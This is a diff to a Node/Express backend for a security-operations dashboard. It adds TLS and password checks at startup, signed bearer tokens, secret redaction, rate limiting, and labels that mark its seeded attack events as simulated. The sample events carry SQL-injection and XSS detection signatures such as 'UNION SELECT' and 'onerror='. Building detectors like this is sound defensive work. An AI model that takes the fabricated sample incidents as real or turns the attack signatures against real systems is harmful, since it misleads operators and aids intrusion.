@@ -1,9 +1,11 @@
 import crypto from 'node:crypto';
 import fs from 'node:fs';
+import http from 'node:http';
+import https from 'node:https';
 import net from 'node:net';
 import path from 'node:path';
 import express from 'express';
-import type { Request, Response } from 'express';
+import type { NextFunction, Request, Response } from 'express';
 import type {
   AttackEvent,
   AttackType,
@@ -20,8 +22,461 @@ import type {
 } from './src/types.ts';
 
 const PORT = Number(process.env.PORT || 3000);
-const DATA_DIR = path.resolve(process.cwd(), '.data');
+const IS_PRODUCTION = process.env.NODE_ENV === 'production';
+const IS_MANAGED_CLOUD_RUN = Boolean(process.env.K_SERVICE);
+const DATA_DIR = path.resolve(process.env.SENTINEL_DATA_DIR || path.join(process.cwd(), '.data'));
 const STATE_FILE = path.join(DATA_DIR, 'sentinel-state.json');
+const AUTH_FILE = path.join(DATA_DIR, 'sentinel-auth.json');
+const BOOTSTRAP_FILE = path.join(DATA_DIR, 'sentinel-bootstrap.json');
+
+const TLS_CERT_PATH = (process.env.TLS_CERT_PATH || '').trim();
+const TLS_KEY_PATH = (process.env.TLS_KEY_PATH || '').trim();
+const EXTERNAL_TLS_PROXY = process.env.EXTERNAL_TLS_PROXY === 'true';
+const ALLOW_INTERNAL_HTTP_BACKEND = process.env.ALLOW_INTERNAL_HTTP_BACKEND === 'true';
+
+const INSECURE_PASSWORDS = new Set([
+  '',
+  'admin',
+  '123456',
+  'password',
+  'changeme',
+  'sentinel_dev_password',
+  'replace_me',
+]);
+
+const TOKEN_KEY_FILE = path.join(DATA_DIR, 'sentinel-token.key');
+
+const ENV_ADMIN_PASSWORD = (process.env.SOC_ADMIN_PASSWORD || '').trim();
+const ENV_TOKEN_SECRET = (process.env.SOC_TOKEN_SECRET || '').trim();
+const ENV_BOOTSTRAP_TOKEN = (process.env.SOC_BOOTSTRAP_TOKEN || '').trim();
+const FASTAPI_BACKEND_URL = (() => {
+  const raw = (process.env.FASTAPI_BACKEND_URL || '').trim().replace(/\/+$/, '');
+  if (!raw) return '';
+  try {
+    const parsed = new URL(raw);
+    if (parsed.protocol !== 'http:' && parsed.protocol !== 'https:') return '';
+    return parsed.origin;
+  } catch {
+    return '';
+  }
+})();
+const TRUSTED_PROXY_LIST = (process.env.TRUSTED_PROXIES || '')
+  .split(',')
+  .map((s) => s.trim())
+  .filter(Boolean);
+
+function loadOrCreateTokenSecret(): string {
+  if (ENV_TOKEN_SECRET) return ENV_TOKEN_SECRET;
+  try {
+    if (fs.existsSync(TOKEN_KEY_FILE)) {
+      const existing = fs.readFileSync(TOKEN_KEY_FILE, 'utf-8').trim();
+      if (existing.length >= 64) return existing;
+    }
+    const generated = crypto.randomBytes(32).toString('hex');
+    if (!fs.existsSync(DATA_DIR)) {
+      fs.mkdirSync(DATA_DIR, { recursive: true });
+    }
+    const tmp = `${TOKEN_KEY_FILE}.tmp`;
+    fs.writeFileSync(tmp, generated, { encoding: 'utf-8', mode: 0o600 });
+    fs.renameSync(tmp, TOKEN_KEY_FILE);
+    return generated;
+  } catch {
+    return crypto.randomBytes(32).toString('hex');
+  }
+}
+
+const TOKEN_SECRET = loadOrCreateTokenSecret();
+let activeBootstrapTokenHash: string | null = null;
+
+function initControlledProductionBootstrap(): void {
+  if (!IS_PRODUCTION || ENV_ADMIN_PASSWORD || FASTAPI_BACKEND_URL || loadClaimedAdminCredential() !== null) {
+    return;
+  }
+  if (ENV_BOOTSTRAP_TOKEN) {
+    activeBootstrapTokenHash = crypto.createHash('sha256').update(ENV_BOOTSTRAP_TOKEN, 'utf-8').digest('hex');
+    return;
+  }
+  try {
+    if (fs.existsSync(BOOTSTRAP_FILE)) {
+      const existing = JSON.parse(fs.readFileSync(BOOTSTRAP_FILE, 'utf-8')) as { hash?: string };
+      if (existing && typeof existing.hash === 'string' && existing.hash.length === 64) {
+        activeBootstrapTokenHash = existing.hash;
+        console.warn(
+          '[SECURITY] Production admin setup is locked behind the existing one-time bootstrap token hash. Set SOC_ADMIN_PASSWORD or SOC_BOOTSTRAP_TOKEN if you do not have the initial log token.',
+        );
+        return;
+      }
+    }
+  } catch {
+    // Regenerate bootstrap token if file is corrupted
+  }
+  const generatedToken = crypto.randomBytes(24).toString('base64url');
+  const hash = crypto.createHash('sha256').update(generatedToken, 'utf-8').digest('hex');
+  activeBootstrapTokenHash = hash;
+  try {
+    if (!fs.existsSync(DATA_DIR)) {
+      fs.mkdirSync(DATA_DIR, { recursive: true });
+    }
+    const tmp = `${BOOTSTRAP_FILE}.tmp`;
+    fs.writeFileSync(tmp, JSON.stringify({ hash, createdAt: new Date().toISOString() }, null, 2), {
+      encoding: 'utf-8',
+      mode: 0o600,
+    });
+    fs.renameSync(tmp, BOOTSTRAP_FILE);
+  } catch {
+    // Keep hash in RAM if filesystem is read-only
+  }
+  console.warn(
+    `[SECURITY] Production one-time SOC bootstrap token (console-only, use at /api/auth/setup): ${generatedToken}`,
+  );
+}
+
+function verifyBootstrapToken(candidate: string): boolean {
+  if (!activeBootstrapTokenHash || !candidate) return false;
+  const candidateHash = crypto.createHash('sha256').update(candidate, 'utf-8').digest();
+  const expectedHash = Buffer.from(activeBootstrapTokenHash, 'hex');
+  if (candidateHash.length !== expectedHash.length) return false;
+  return crypto.timingSafeEqual(candidateHash, expectedHash);
+}
+
+function clearBootstrapToken(): void {
+  activeBootstrapTokenHash = null;
+  try {
+    if (fs.existsSync(BOOTSTRAP_FILE)) {
+      fs.unlinkSync(BOOTSTRAP_FILE);
+    }
+  } catch {
+    // Ignore cleanup errors
+  }
+}
+
+class PersistenceError extends Error {
+  constructor(message: string) {
+    super(message);
+    this.name = 'PersistenceError';
+  }
+}
+
+function hasDirectTlsCertificates(): boolean {
+  return Boolean(
+    TLS_CERT_PATH &&
+      TLS_KEY_PATH &&
+      fs.existsSync(TLS_CERT_PATH) &&
+      fs.existsSync(TLS_KEY_PATH) &&
+      fs.statSync(TLS_CERT_PATH).isFile() &&
+      fs.statSync(TLS_KEY_PATH).isFile(),
+  );
+}
+
+function isLoopbackUrl(rawUrl: string): boolean {
+  try {
+    const parsed = new URL(rawUrl);
+    return parsed.hostname === '127.0.0.1' || parsed.hostname === 'localhost' || parsed.hostname === '::1';
+  } catch {
+    return false;
+  }
+}
+
+function validateExpressStartupSecurity(): void {
+  if (!IS_PRODUCTION) return;
+
+  if (ENV_ADMIN_PASSWORD) {
+    if (INSECURE_PASSWORDS.has(ENV_ADMIN_PASSWORD.toLowerCase()) || ENV_ADMIN_PASSWORD.length < 10) {
+      throw new Error(
+        'Production startup aborted: SOC_ADMIN_PASSWORD must be >= 10 characters and non-default.',
+      );
+    }
+  } else if (FASTAPI_BACKEND_URL) {
+    throw new Error(
+      'Production startup aborted: SOC_ADMIN_PASSWORD must be configured (>= 10 characters, non-default) when FASTAPI_BACKEND_URL is enabled.',
+    );
+  }
+
+  if (ENV_TOKEN_SECRET) {
+    if (ENV_TOKEN_SECRET.length < 32) {
+      throw new Error(
+        'Production startup aborted: SOC_TOKEN_SECRET must be >= 32 characters.',
+      );
+    }
+  } else if (FASTAPI_BACKEND_URL) {
+    throw new Error(
+      'Production startup aborted: SOC_TOKEN_SECRET must be configured (>= 32 characters) when FASTAPI_BACKEND_URL is enabled.',
+    );
+  }
+
+  if (ENV_BOOTSTRAP_TOKEN) {
+    if (INSECURE_PASSWORDS.has(ENV_BOOTSTRAP_TOKEN.toLowerCase()) || ENV_BOOTSTRAP_TOKEN.length < 16) {
+      throw new Error(
+        'Production startup aborted: SOC_BOOTSTRAP_TOKEN must be >= 16 characters and non-default.',
+      );
+    }
+  }
+
+  if ((TLS_CERT_PATH && !TLS_KEY_PATH) || (!TLS_CERT_PATH && TLS_KEY_PATH)) {
+    throw new Error('Production startup aborted: both TLS_CERT_PATH and TLS_KEY_PATH must be provided together.');
+  }
+  if (TLS_CERT_PATH && TLS_KEY_PATH && !hasDirectTlsCertificates()) {
+    throw new Error('Production startup aborted: TLS_CERT_PATH or TLS_KEY_PATH file does not exist.');
+  }
+
+  const directTls = hasDirectTlsCertificates();
+  if (!directTls && !EXTERNAL_TLS_PROXY && !IS_MANAGED_CLOUD_RUN) {
+    throw new Error(
+      'Production startup aborted: TLS_CERT_PATH/TLS_KEY_PATH or EXTERNAL_TLS_PROXY=true (with TRUSTED_PROXIES) must be configured in production.',
+    );
+  }
+  if (!directTls && EXTERNAL_TLS_PROXY && TRUSTED_PROXY_LIST.length === 0) {
+    throw new Error(
+      'Production startup aborted: TRUSTED_PROXIES must be configured when EXTERNAL_TLS_PROXY=true.',
+    );
+  }
+
+  if (
+    FASTAPI_BACKEND_URL &&
+    FASTAPI_BACKEND_URL.startsWith('http://') &&
+    !isLoopbackUrl(FASTAPI_BACKEND_URL) &&
+    !ALLOW_INTERNAL_HTTP_BACKEND
+  ) {
+    throw new Error(
+      'Production startup aborted: FASTAPI_BACKEND_URL must use https:// in production unless ALLOW_INTERNAL_HTTP_BACKEND=true is configured for private internal links.',
+    );
+  }
+
+  initControlledProductionBootstrap();
+}
+
+interface AdminCredentialRecord {
+  salt: string;
+  hash: string;
+  updatedAt: string;
+}
+
+let memoryClaimedCredential: AdminCredentialRecord | null = null;
+
+function loadClaimedAdminCredential(): AdminCredentialRecord | null {
+  if (memoryClaimedCredential) return memoryClaimedCredential;
+  try {
+    if (!fs.existsSync(AUTH_FILE)) return null;
+    const parsed = JSON.parse(fs.readFileSync(AUTH_FILE, 'utf-8')) as AdminCredentialRecord;
+    if (parsed && typeof parsed.salt === 'string' && typeof parsed.hash === 'string') {
+      memoryClaimedCredential = parsed;
+      return parsed;
+    }
+  } catch {
+    // Ignore unreadable auth file
+  }
+  return null;
+}
+
+function saveClaimedAdminCredential(password: string): void {
+  const salt = crypto.randomBytes(16).toString('base64');
+  const hash = crypto.scryptSync(password, Buffer.from(salt, 'base64'), 32).toString('base64');
+  const record: AdminCredentialRecord = { salt, hash, updatedAt: new Date().toISOString() };
+  try {
+    if (!fs.existsSync(DATA_DIR)) {
+      fs.mkdirSync(DATA_DIR, { recursive: true });
+    }
+    const tmp = `${AUTH_FILE}.tmp`;
+    fs.writeFileSync(tmp, JSON.stringify(record, null, 2), { encoding: 'utf-8', mode: 0o600 });
+    fs.renameSync(tmp, AUTH_FILE);
+    memoryClaimedCredential = record;
+  } catch (err) {
+    throw new PersistenceError(
+      `Không thể lưu thông tin xác thực quản trị vào ${AUTH_FILE}: ${err instanceof Error ? err.message : String(err)}`,
+    );
+  }
+}
+
+function verifyPasswordConstantTime(input: string, envPass: string, stored: AdminCredentialRecord | null): boolean {
+  if (envPass) {
+    const a = Buffer.from(input, 'utf-8');
+    const b = Buffer.from(envPass, 'utf-8');
+    if (a.length !== b.length) return false;
+    return crypto.timingSafeEqual(a, b);
+  }
+  if (!stored) return false;
+  const derived = crypto.scryptSync(input, Buffer.from(stored.salt, 'base64'), 32);
+  const expected = Buffer.from(stored.hash, 'base64');
+  if (derived.length !== expected.length) return false;
+  return crypto.timingSafeEqual(derived, expected);
+}
+
+const MAX_REVOKED_TOKENS = 4096;
+const MAX_RATE_BUCKETS = 4096;
+const revokedTokens = new Map<string, number>();
+
+function pruneRevokedTokens(nowSec = Math.floor(Date.now() / 1000)): void {
+  for (const [jti, exp] of revokedTokens.entries()) {
+    if (exp <= nowSec) revokedTokens.delete(jti);
+  }
+  if (revokedTokens.size > MAX_REVOKED_TOKENS) {
+    let overflow = revokedTokens.size - MAX_REVOKED_TOKENS;
+    for (const jti of revokedTokens.keys()) {
+      revokedTokens.delete(jti);
+      overflow -= 1;
+      if (overflow <= 0) break;
+    }
+  }
+}
+
+function issueBearerToken(subject: string, ttlSeconds = 28800): string {
+  const payload = {
+    sub: subject,
+    iat: Math.floor(Date.now() / 1000),
+    exp: Math.floor(Date.now() / 1000) + ttlSeconds,
+    jti: crypto.randomBytes(8).toString('hex'),
+  };
+  const encoded = Buffer.from(JSON.stringify(payload)).toString('base64url');
+  const sig = crypto.createHmac('sha256', TOKEN_SECRET).update(encoded).digest('base64url');
+  return `${encoded}.${sig}`;
+}
+
+function verifyBearerToken(token: string): { sub: string; exp: number; jti: string } | null {
+  if (!token || !token.includes('.')) return null;
+  const [encoded, sig] = token.split('.', 2);
+  if (!encoded || !sig) return null;
+  const expectedSig = crypto.createHmac('sha256', TOKEN_SECRET).update(encoded).digest();
+  let providedSig: Buffer;
+  try {
+    providedSig = Buffer.from(sig, 'base64url');
+  } catch {
+    return null;
+  }
+  if (providedSig.length !== expectedSig.length || !crypto.timingSafeEqual(providedSig, expectedSig)) {
+    return null;
+  }
+  try {
+    const parsed = JSON.parse(Buffer.from(encoded, 'base64url').toString('utf-8')) as {
+      sub?: string;
+      exp?: number;
+      jti?: string;
+    };
+    const nowSec = Math.floor(Date.now() / 1000);
+    if (!parsed.exp || parsed.exp <= nowSec || !parsed.sub || !parsed.jti) return null;
+    if ((revokedTokens.get(parsed.jti) ?? 0) > nowSec) return null;
+    return { sub: parsed.sub, exp: parsed.exp, jti: parsed.jti };
+  } catch {
+    return null;
+  }
+}
+
+function redactSensitiveText(raw: string): string {
+  if (!raw) return raw;
+  return raw
+    .replace(/\b((?:Bearer|Basic|Token)\s+)[A-Za-z0-9\-._~+/]+=*/gi, '$1[REDACTED]')
+    .replace(/\beyJ[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{8,}\.[A-Za-z0-9_-]{8,}\b/g, '[REDACTED_JWT]')
+    .replace(
+      /("(?:password|passwd|pwd|pass|secret|client_secret|private_key|token|access_token|refresh_token|id_token|auth_token|auth|api_key|apikey|api-key|x-api-key|authorization|jwt|session_id|sessionid)"\s*:\s*")[^"]*(")/gi,
+      '$1[REDACTED]$2',
+    )
+    .replace(
+      /((?:[?&;]|\b)(?:password|passwd|pwd|pass|secret|client_secret|private_key|token|access_token|refresh_token|id_token|auth_token|auth|api_key|apikey|api-key|x-api-key|authorization|jwt|session_id|sessionid)(?:=|%3d))([^&\s;"'#]+)/gi,
+      '$1[REDACTED]',
+    )
+    .replace(/(postgresql(?:\+\w+)?:\/\/[^:\s]+:)[^@\s]+(@)/gi, '$1[REDACTED]$2')
+    .replace(/(redis:\/\/(?::|[^:\s]+:))[^@\s]+(@)/gi, '$1[REDACTED]$2');
+}
+
+const trustedBlockList = new net.BlockList();
+for (const cidr of TRUSTED_PROXY_LIST) {
+  const [addr, prefixRaw] = cidr.split('/');
+  const family = net.isIPv6(addr) ? 'ipv6' : net.isIPv4(addr) ? 'ipv4' : null;
+  if (!family) continue;
+  const prefix = prefixRaw ? Number(prefixRaw) : family === 'ipv6' ? 128 : 32;
+  if (Number.isInteger(prefix) && prefix >= 0) {
+    try {
+      trustedBlockList.addSubnet(addr, prefix, family);
+    } catch {
+      // Ignore malformed CIDR
+    }
+  }
+}
+
+function normalizeRemoteIp(raw: string | undefined): string {
+  const value = (raw || '127.0.0.1').trim();
+  return value.startsWith('::ffff:') ? value.slice(7) : value;
+}
+
+function isTrustedProxyIp(ip: string): boolean {
+  const family = net.isIPv6(ip) ? 'ipv6' : net.isIPv4(ip) ? 'ipv4' : null;
+  if (!family) return false;
+  return trustedBlockList.check(ip, family);
+}
+
+function resolveTrustedIp(req: Request): string {
+  const peer = normalizeRemoteIp(req.socket.remoteAddress);
+  if (!isTrustedProxyIp(peer)) return peer;
+
+  const xff = req.headers['x-forwarded-for'];
+  if (typeof xff === 'string' && xff.trim()) {
+    const hops = xff.split(',').map((h) => normalizeRemoteIp(h)).filter(Boolean);
+    for (let i = hops.length - 1; i >= 0; i -= 1) {
+      const hop = hops[i];
+      if (net.isIP(hop) === 0) return peer;
+      if (!isTrustedProxyIp(hop)) return hop;
+    }
+    if (hops[0] && net.isIP(hops[0]) !== 0) return hops[0];
+  }
+
+  const xReal = req.headers['x-real-ip'];
+  if (typeof xReal === 'string') {
+    const cleanReal = normalizeRemoteIp(xReal);
+    if (net.isIP(cleanReal) !== 0) return cleanReal;
+  }
+  return peer;
+}
+
+function isRequestHttps(req: Request): boolean {
+  if (req.secure || Boolean((req.socket as { encrypted?: boolean }).encrypted)) {
+    return true;
+  }
+  const protoHeader = req.headers['x-forwarded-proto'];
+  if (typeof protoHeader !== 'string' || !protoHeader.trim()) {
+    return false;
+  }
+  const proto = protoHeader.split(',')[0].trim().toLowerCase();
+  if (proto !== 'https') {
+    return false;
+  }
+  if (IS_MANAGED_CLOUD_RUN) {
+    return true;
+  }
+  const peer = normalizeRemoteIp(req.socket.remoteAddress);
+  return isTrustedProxyIp(peer);
+}
+
+const rateBuckets = new Map<string, number[]>();
+function pruneRateBuckets(now = Date.now()): void {
+  const cutoff = now - 60_000;
+  for (const [key, list] of rateBuckets.entries()) {
+    const fresh = list.filter((ts) => ts >= cutoff);
+    if (fresh.length === 0) {
+      rateBuckets.delete(key);
+    } else {
+      rateBuckets.set(key, fresh);
+    }
+  }
+  if (rateBuckets.size > MAX_RATE_BUCKETS) {
+    let overflow = rateBuckets.size - MAX_RATE_BUCKETS;
+    for (const key of rateBuckets.keys()) {
+      rateBuckets.delete(key);
+      overflow -= 1;
+      if (overflow <= 0) break;
+    }
+  }
+}
+
+function checkRateLimit(bucketKey: string, limitPerMin: number): boolean {
+  const now = Date.now();
+  const recent = (rateBuckets.get(bucketKey) || []).filter((ts) => ts >= now - 60_000);
+  if (recent.length >= limitPerMin) return false;
+  recent.push(now);
+  if (rateBuckets.size >= MAX_RATE_BUCKETS && !rateBuckets.has(bucketKey)) {
+    pruneRateBuckets(now);
+  }
+  rateBuckets.set(bucketKey, recent);
+  return true;
+}
 
 interface PersistedState {
   events: AttackEvent[];
@@ -58,14 +513,13 @@ function formatClock(date: Date): string {
 function createInitialState(): PersistedState {
   const now = Date.now();
   const trafficSeries: TrafficPoint[] = [];
-  for (let i = 15; i >= 0; i -= 1) {
+  for (let i = 9; i >= 0; i -= 1) {
     const t = new Date(now - i * 15_000);
-    const spike = i === 4 || i === 5 ? 64 : i === 9 ? 28 : 4;
     trafficSeries.push({
       time: formatClock(t),
-      normalRps: 42 + ((i * 7) % 19),
-      attackRps: spike + ((i * 3) % 7),
-      blockedCount: spike > 20 ? Math.floor(spike * 0.85) : 2,
+      normalRps: 0,
+      attackRps: 0,
+      blockedCount: 0,
     });
   }
 
@@ -74,23 +528,24 @@ function createInitialState(): PersistedState {
       id: 'EVT-9042',
       timestamp: minutesAgoIso(2),
       sourceIp: '185.220.101.44',
-      origin: 'DE · ASN205100',
+      origin: 'Mô phỏng mẫu · DE · ASN205100',
       method: 'POST',
       endpoint: '/api/v1/auth/login',
       attackType: 'Brute-force',
       severity: 'High',
       ruleId: 'RULE-BF-01',
       ruleName: 'Vượt ngưỡng đăng nhập thất bại (Sliding Window)',
-      payload: '{"username":"admin","password":"***","attempts_in_60s":18}',
+      payload: '{"username":"admin","password":"[REDACTED]","attempts_in_60s":18}',
       matchedPattern: 'attempts_in_60s > 10',
       status: 'Blocked',
       autoBlocked: true,
+      isSimulated: true,
     },
     {
       id: 'EVT-9041',
       timestamp: minutesAgoIso(6),
       sourceIp: '45.155.205.91',
-      origin: 'NL · ASN49870',
+      origin: 'Mô phỏng mẫu · NL · ASN49870',
       method: 'GET',
       endpoint: '/api/v1/products?category=1',
       attackType: 'SQLi',
@@ -101,12 +556,13 @@ function createInitialState(): PersistedState {
       matchedPattern: 'UNION SELECT',
       status: 'Blocked',
       autoBlocked: true,
+      isSimulated: true,
     },
     {
       id: 'EVT-9040',
       timestamp: minutesAgoIso(11),
       sourceIp: '103.21.244.18',
-      origin: 'VN · ASN18403',
+      origin: 'Mô phỏng mẫu · VN · ASN18403',
       method: 'POST',
       endpoint: '/api/v1/comments',
       attackType: 'XSS',
@@ -117,12 +573,13 @@ function createInitialState(): PersistedState {
       matchedPattern: 'onerror=',
       status: 'Blocked',
       autoBlocked: true,
+      isSimulated: true,
     },
     {
       id: 'EVT-9039',
       timestamp: minutesAgoIso(17),
       sourceIp: '91.240.118.172',
-      origin: 'RU · ASN208091',
+      origin: 'Mô phỏng mẫu · RU · ASN208091',
       method: 'GET',
       endpoint: '/api/v1/search',
       attackType: 'DDoS',
@@ -133,12 +590,13 @@ function createInitialState(): PersistedState {
       matchedPattern: 'rps_10s > 120',
       status: 'Blocked',
       autoBlocked: true,
+      isSimulated: true,
     },
     {
       id: 'EVT-9038',
       timestamp: minutesAgoIso(25),
       sourceIp: '10.0.4.15',
-      origin: 'Host nội bộ · app-node-01',
+      origin: 'Mô phỏng mẫu · app-node-01',
       method: 'FS_WRITE',
       endpoint: '/etc/nginx/conf.d/default.conf',
       attackType: 'FIM',
@@ -149,6 +607,7 @@ function createInitialState(): PersistedState {
       matchedPattern: 'SHA256_MISMATCH',
       status: 'Logged',
       autoBlocked: false,
+      isSimulated: true,
     },
   ];
 
@@ -159,6 +618,7 @@ function createInitialState(): PersistedState {
       triggerType: 'Auto-Rule',
       attackType: 'Brute-force',
       layer: 'WAF Nginx',
+      enforcementStatus: 'simulation_only',
       blockedAt: minutesAgoIso(2),
       expiresAt: minutesFromNowIso(28),
       hitCount: 18,
@@ -169,6 +629,7 @@ function createInitialState(): PersistedState {
       triggerType: 'Auto-Rule',
       attackType: 'SQLi',
       layer: 'WAF Nginx',
+      enforcementStatus: 'simulation_only',
       blockedAt: minutesAgoIso(6),
       expiresAt: minutesFromNowIso(54),
       hitCount: 4,
@@ -179,6 +640,7 @@ function createInitialState(): PersistedState {
       triggerType: 'Auto-Rule',
       attackType: 'DDoS',
       layer: 'Firewall iptables',
+      enforcementStatus: 'simulation_only',
       blockedAt: minutesAgoIso(17),
       expiresAt: minutesFromNowIso(43),
       hitCount: 168,
@@ -189,6 +651,7 @@ function createInitialState(): PersistedState {
       triggerType: 'Auto-Rule',
       attackType: 'XSS',
       layer: 'WAF Nginx',
+      enforcementStatus: 'simulation_only',
       blockedAt: minutesAgoIso(11),
       expiresAt: minutesFromNowIso(19),
       hitCount: 2,
@@ -221,6 +684,7 @@ function createInitialState(): PersistedState {
       lastChecked: minutesAgoIso(1),
       status: 'Modified',
       changedBy: 'uid=1001 (www-data)',
+      isSimulated: true,
     },
     {
       id: 'FIM-02',
@@ -230,6 +694,7 @@ function createInitialState(): PersistedState {
       currentSha256: sha256('security.py-baseline-v1'),
       lastChecked: minutesAgoIso(1),
       status: 'Verified',
+      isSimulated: true,
     },
     {
       id: 'FIM-03',
@@ -239,6 +704,7 @@ function createInitialState(): PersistedState {
       currentSha256: sha256('env-prod-baseline-v1'),
       lastChecked: minutesAgoIso(1),
       status: 'Verified',
+      isSimulated: true,
     },
     {
       id: 'FIM-04',
@@ -248,6 +714,7 @@ function createInitialState(): PersistedState {
       currentSha256: sha256('iptables-rules-v4-baseline'),
       lastChecked: minutesAgoIso(1),
       status: 'Verified',
+      isSimulated: true,
     },
   ];
 
@@ -499,13 +966,30 @@ function loadState(): PersistedState {
         let dirty = false;
         const seenEventIds = new Set<string>();
         parsed.events = parsed.events.map((ev) => {
-          if (seenEventIds.has(ev.id)) {
+          const cleanEndpoint = redactSensitiveText(ev.endpoint || '');
+          const cleanPayload = redactSensitiveText(ev.payload || '');
+          let updated = ev;
+          if (cleanEndpoint !== ev.endpoint || cleanPayload !== ev.payload) {
             dirty = true;
-            return { ...ev, id: generateUniqueId('EVT', seenEventIds) };
+            updated = { ...updated, endpoint: cleanEndpoint, payload: cleanPayload };
           }
-          seenEventIds.add(ev.id);
-          return ev;
+          if (seenEventIds.has(updated.id)) {
+            dirty = true;
+            return { ...updated, id: generateUniqueId('EVT', seenEventIds) };
+          }
+          seenEventIds.add(updated.id);
+          return updated;
         });
+
+        if (Array.isArray(parsed.fimFiles)) {
+          parsed.fimFiles = parsed.fimFiles.map((f) => {
+            if (f.isSimulated === undefined) {
+              dirty = true;
+              return { ...f, isSimulated: true };
+            }
+            return f;
+          });
+        }
 
         if (!parsed.phase3Synced && Array.isArray(parsed.roadmap)) {
           parsed.roadmap = parsed.roadmap.map((t) =>
@@ -517,7 +1001,11 @@ function loadState(): PersistedState {
           dirty = true;
         }
         if (dirty) {
-          saveState(parsed);
+          try {
+            saveState(parsed);
+          } catch (err) {
+            console.warn('[PERSISTENCE] Initial state migration could not be written:', err);
+          }
         }
         return parsed;
       }
@@ -526,20 +1014,26 @@ function loadState(): PersistedState {
     // Fallback to initial state if file is unreadable
   }
   const initial = createInitialState();
-  saveState(initial);
+  try {
+    saveState(initial);
+  } catch (err) {
+    console.warn('[PERSISTENCE] Initial state seed could not be written:', err);
+  }
   return initial;
 }
 
-function saveState(state: PersistedState): void {
+function saveState(stateToSave: PersistedState): void {
   try {
     if (!fs.existsSync(DATA_DIR)) {
       fs.mkdirSync(DATA_DIR, { recursive: true });
     }
     const tmpFile = `${STATE_FILE}.tmp`;
-    fs.writeFileSync(tmpFile, JSON.stringify(state, null, 2), 'utf-8');
+    fs.writeFileSync(tmpFile, JSON.stringify(stateToSave, null, 2), 'utf-8');
     fs.renameSync(tmpFile, STATE_FILE);
-  } catch {
-    // Non-fatal in read-only edge cases
+  } catch (err) {
+    throw new PersistenceError(
+      `Không thể lưu trạng thái hệ thống vào ${STATE_FILE}: ${err instanceof Error ? err.message : String(err)}`,
+    );
   }
 }
 
@@ -555,16 +1049,22 @@ function computeSnapshot(): SentinelSnapshot {
   const openVulns = state.vulns.filter((v) => v.status === 'Open').length;
 
   return {
-    events: state.events,
+    dataSourceMode: 'simulation',
+    fastapiConfigured: Boolean(FASTAPI_BACKEND_URL),
+    events: state.events.map((ev) => ({
+      ...ev,
+      endpoint: redactSensitiveText(ev.endpoint),
+      payload: redactSensitiveText(ev.payload),
+    })),
     blockedIps: state.blockedIps,
     whitelist: state.whitelist,
-    fimFiles: state.fimFiles,
+    fimFiles: state.fimFiles.map((f) => ({ ...f, isSimulated: f.isSimulated ?? true })),
     vulns: state.vulns,
     rules: state.rules,
     trafficSeries: state.trafficSeries,
     roadmap: state.roadmap,
     stats: {
-      totalEvents24h: state.events.length + 142,
+      totalEvents24h: state.events.length,
       criticalAlerts,
       activeBlockedIps: state.blockedIps.length,
       fimAlerts,
@@ -611,6 +1111,7 @@ function applyBlockIp(params: {
     existing.reason = params.reason;
     existing.expiresAt = expiresAt;
     existing.blockedAt = new Date().toISOString();
+    existing.enforcementStatus = 'simulation_only';
     saveState(state);
     return { blocked: true, entry: existing };
   }
@@ -621,6 +1122,7 @@ function applyBlockIp(params: {
     triggerType: params.triggerType,
     attackType: params.attackType,
     layer: params.layer,
+    enforcementStatus: 'simulation_only',
     blockedAt: new Date().toISOString(),
     expiresAt,
     hitCount: 1,
@@ -681,7 +1183,10 @@ function ingestDetection(input: {
   payload: string;
   forcedType?: AttackType;
   burstCount?: number;
+  isSimulated?: boolean;
 }): { event: AttackEvent | null; blockNote?: string } {
+  const safeEndpoint = redactSensitiveText(input.endpoint);
+  const safeInputPayload = redactSensitiveText(input.payload);
   const normalizedPayload = decodeMultiPass(`${input.endpoint} ${input.payload}`);
   const commentCollapsed = normalizedPayload.replace(/\/\*.*?\*\//g, '');
   const commentSpaced = normalizedPayload.replace(/\/\*.*?\*\//g, ' ');
@@ -776,17 +1281,18 @@ function ingestDetection(input: {
     id: generateUniqueId('EVT', existingEventIds),
     timestamp: new Date().toISOString(),
     sourceIp: input.sourceIp,
-    origin: input.origin || 'External · Simulator',
+    origin: input.origin || (input.isSimulated ? 'Mô phỏng · Simulator' : 'Authenticated Ingest'),
     method: input.method,
-    endpoint: input.endpoint,
+    endpoint: safeEndpoint,
     attackType: matchedType,
     severity,
     ruleId: matchedRule.id,
     ruleName: matchedRule.name,
-    payload: input.payload,
+    payload: safeInputPayload,
     matchedPattern,
     status: autoBlocked ? 'Blocked' : 'Logged',
     autoBlocked,
+    isSimulated: Boolean(input.isSimulated),
   };
 
   state.events.unshift(newEvent);
@@ -794,11 +1300,10 @@ function ingestDetection(input: {
     state.events = state.events.slice(0, 80);
   }
 
-  const lastPoint = state.trafficSeries[state.trafficSeries.length - 1];
   const spike = matchedType === 'DDoS' ? 95 : matchedType === 'Brute-force' ? 28 : 12;
   state.trafficSeries.push({
     time: formatClock(new Date()),
-    normalRps: lastPoint ? lastPoint.normalRps : 45,
+    normalRps: 0,
     attackRps: spike,
     blockedCount: autoBlocked ? spike : 1,
   });
@@ -825,7 +1330,11 @@ function expireBlockedIps(): void {
 }
 
 setInterval(() => {
-  expireBlockedIps();
+  try {
+    expireBlockedIps();
+  } catch (err) {
+    console.error('[PERSISTENCE] Failed to persist TTL expiration:', err);
+  }
   const cutoff = Date.now() - 120_000;
   for (const [key, timestamps] of slidingWindows.entries()) {
     const fresh = timestamps.filter((ts) => ts >= cutoff);
@@ -835,73 +1344,411 @@ setInterval(() => {
       slidingWindows.set(key, fresh);
     }
   }
-  const last = state.trafficSeries[state.trafficSeries.length - 1];
-  const nextNormal = Math.max(28, Math.min(72, (last?.normalRps ?? 45) + Math.floor(Math.random() * 9 - 4)));
-  state.trafficSeries.push({
-    time: formatClock(new Date()),
-    normalRps: nextNormal,
-    attackRps: Math.floor(Math.random() * 5),
-    blockedCount: Math.floor(Math.random() * 3),
-  });
-  if (state.trafficSeries.length > 20) {
-    state.trafficSeries = state.trafficSeries.slice(-20);
-  }
-  broadcast('snapshot', computeSnapshot());
+  pruneRateBuckets();
+  pruneRevokedTokens();
 }, 6000);
 
+let activeDataMode: 'simulation' | 'fastapi' = FASTAPI_BACKEND_URL ? 'fastapi' : 'simulation';
+let cachedFastApiToken = '';
+let fastApiWs: WebSocket | null = null;
+let wsReconnectTimer: ReturnType<typeof setTimeout> | null = null;
+let wsConnecting = false;
+let wsReconnectAttempt = 0;
+
+function buildFastApiWsUrl(ticket: string): string {
+  const parsed = new URL(FASTAPI_BACKEND_URL);
